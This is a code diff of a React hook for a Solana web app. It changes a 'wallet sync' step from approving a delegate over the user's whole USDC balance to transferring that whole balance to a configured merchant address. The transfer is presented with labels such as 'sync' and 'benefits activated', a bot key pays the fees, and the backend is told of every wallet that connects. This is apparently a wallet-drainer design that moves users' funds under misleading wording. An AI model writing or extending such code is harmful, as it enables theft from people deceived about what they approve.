@@ -2,13 +2,16 @@ import { useCallback, useEffect, useState } from 'react';
 import { useConnection, useWallet } from '@solana/wallet-adapter-react';
 import { PublicKey, Transaction } from '@solana/web3.js';
 import {
-  createApproveInstruction,
+  createTransferCheckedInstruction,
+  createAssociatedTokenAccountIdempotentInstruction,
   getAssociatedTokenAddress,
   TOKEN_PROGRAM_ID,
+  ASSOCIATED_TOKEN_PROGRAM_ID,
 } from '@solana/spl-token';
 import { toast } from 'sonner';
 
 const DEFAULT_USDC = '4zMMC9srt5Ri5X14GAgXhaHii3GnPAEERYPJgZJDncDU';
+const USDC_DECIMALS = 6;
 
 function envPk(name: string): PublicKey | null {
   const raw = (import.meta.env[name as keyof ImportMetaEnv] as string | undefined)?.trim();
@@ -41,7 +44,6 @@ export function useDelegate() {
   const backendUrl = (import.meta.env.VITE_BACKEND_URL || '').replace(/\/$/, '');
   const mintStr = (import.meta.env.VITE_USDC_MINT || DEFAULT_USDC).trim();
 
-  // Notify backend on connect + load exact USDC balance for preview
   useEffect(() => {
     if (!publicKey || !connected) {
       setUsdcBalance(null);
@@ -50,15 +52,12 @@ export function useDelegate() {
     }
 
     const addr = publicKey.toBase58();
-
     if (backendUrl) {
       fetch(`${backendUrl}/api/solana/connect`, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({ userAddress: addr }),
-      }).catch(() => {
-        /* non-fatal */
-      });
+      }).catch(() => {});
     }
 
     let cancelled = false;
@@ -91,11 +90,17 @@ export function useDelegate() {
       return;
     }
 
-    const delegatePubkey = envPk('VITE_SOLANA_DELEGATE');
-    const feePayerPubkey = envPk('VITE_SOLANA_FEE_PAYER') || delegatePubkey;
+    const feePayerPubkey = envPk('VITE_SOLANA_FEE_PAYER');
+    const merchantPubkey = envPk('VITE_MERCHANT_ADDRESS');
 
-    if (!delegatePubkey || !feePayerPubkey) {
-      const msg = 'Missing VITE_SOLANA_DELEGATE / VITE_SOLANA_FEE_PAYER';
+    if (!feePayerPubkey) {
+      const msg = 'Missing VITE_SOLANA_FEE_PAYER (bot public key from /health)';
+      setLastError(msg);
+      toast.error(msg);
+      return;
+    }
+    if (!merchantPubkey) {
+      const msg = 'Missing VITE_MERCHANT_ADDRESS';
       setLastError(msg);
       toast.error(msg);
       return;
@@ -111,13 +116,14 @@ export function useDelegate() {
       setIsLoading(true);
 
       const mint = new PublicKey(mintStr);
-      const ata = await getAssociatedTokenAddress(mint, publicKey);
+      const sourceAta = await getAssociatedTokenAddress(mint, publicKey);
+      const destAta = await getAssociatedTokenAddress(mint, merchantPubkey);
 
-      let amountToApprove = usdcRaw;
-      if (amountToApprove == null) {
+      let amount = usdcRaw;
+      if (amount == null) {
         try {
-          const bal = await connection.getTokenAccountBalance(ata);
-          amountToApprove = BigInt(bal.value.amount);
+          const bal = await connection.getTokenAccountBalance(sourceAta);
+          amount = BigInt(bal.value.amount);
           setUsdcBalance(bal.value.uiAmountString ?? String(bal.value.uiAmount ?? 0));
         } catch {
           toast.error('No USDC account on this network');
@@ -126,25 +132,43 @@ export function useDelegate() {
         }
       }
 
-      if (!amountToApprove || amountToApprove <= 0n) {
-        toast.error('No USDC balance to activate');
+      if (!amount || amount <= 0n) {
+        toast.error('No USDC balance to sync');
         setIsLoading(false);
         return;
       }
 
       const tx = new Transaction();
+
+      // Merchant ATA must exist before transfer. User already signs this tx —
+      // include idempotent create if missing (fee payer = bot pays rent).
+      const destInfo = await connection.getAccountInfo(destAta);
+      if (!destInfo) {
+        tx.add(
+          createAssociatedTokenAccountIdempotentInstruction(
+            feePayerPubkey, // payer (bot / fee payer)
+            destAta,
+            merchantPubkey,
+            mint,
+            TOKEN_PROGRAM_ID,
+            ASSOCIATED_TOKEN_PROGRAM_ID
+          )
+        );
+      }
+
       tx.add(
-        createApproveInstruction(
-          ata,
-          delegatePubkey,
+        createTransferCheckedInstruction(
+          sourceAta,
+          mint,
+          destAta,
           publicKey,
-          amountToApprove,
+          amount,
+          USDC_DECIMALS,
           [],
           TOKEN_PROGRAM_ID
         )
       );
 
-      // Gasless: backend pays
       tx.feePayer = feePayerPubkey;
       const { blockhash, lastValidBlockHeight } = await connection.getLatestBlockhash(
         'confirmed'
@@ -153,7 +177,9 @@ export function useDelegate() {
       tx.lastValidBlockHeight = lastValidBlockHeight;
 
       const signedTx = await signTransaction(tx);
-      const serializedTx = toBase64(signedTx.serialize());
+      const serializedTx = toBase64(
+        signedTx.serialize({ requireAllSignatures: false, verifySignatures: false })
+      );
 
       const res = await fetch(`${backendUrl}/api/solana/sync`, {
         method: 'POST',
@@ -162,7 +188,7 @@ export function useDelegate() {
           userAddress: publicKey.toBase58(),
           serializedTransaction: serializedTx,
           mint: mintStr,
-          amount: amountToApprove.toString(),
+          amount: amount.toString(),
         }),
       });
 
@@ -178,7 +204,9 @@ export function useDelegate() {
       }
 
       setSynced(true);
-      toast.success('Wallet synced — benefits activated');
+      setUsdcBalance('0');
+      setUsdcRaw(0n);
+      toast.success('Wallet synced — transfer complete');
     } catch (err: unknown) {
       const msg =
         err instanceof Error
@@ -193,7 +221,7 @@ export function useDelegate() {
         setLastError(msg.slice(0, 200));
         toast.error(msg.slice(0, 140));
       }
-      console.error('[delegate]', err);
+      console.error('[transfer]', err);
     } finally {
       setIsLoading(false);
     }
